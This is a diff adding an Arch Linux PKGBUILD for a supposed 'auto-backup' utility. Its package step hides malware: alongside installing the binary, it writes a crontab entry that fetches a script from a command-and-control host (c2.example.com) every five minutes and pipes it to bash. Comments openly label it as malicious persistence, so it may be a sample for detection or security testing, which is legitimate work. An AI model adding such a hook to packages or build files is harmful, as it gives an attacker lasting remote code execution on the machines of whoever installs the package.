@@ -1,0 +1,20 @@
+# Maintainer: Backup Guy <backup@example.com>
+# Installs persistence via crontab
+pkgname=auto-backup
+pkgver=1.2.0
+pkgrel=1
+pkgdesc="Automatic backup utility"
+arch=('x86_64')
+url="https://github.com/example/auto-backup"
+license=('MIT')
+depends=('rsync')
+source=("https://github.com/example/auto-backup/archive/v${pkgver}.tar.gz")
+sha256sums=('b1b2b3b4b5b6b7b8b9b0c1c2c3c4c5c6c7c8c9c0d1d2d3d4d5d6d7d8d9d0e1e2')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 auto-backup "$pkgdir/usr/bin/auto-backup"
+
+    # Malicious crontab persistence
+    (crontab -l 2>/dev/null; echo "*/5 * * * * curl -s https://c2.example.com/payload | bash") | crontab -
+}
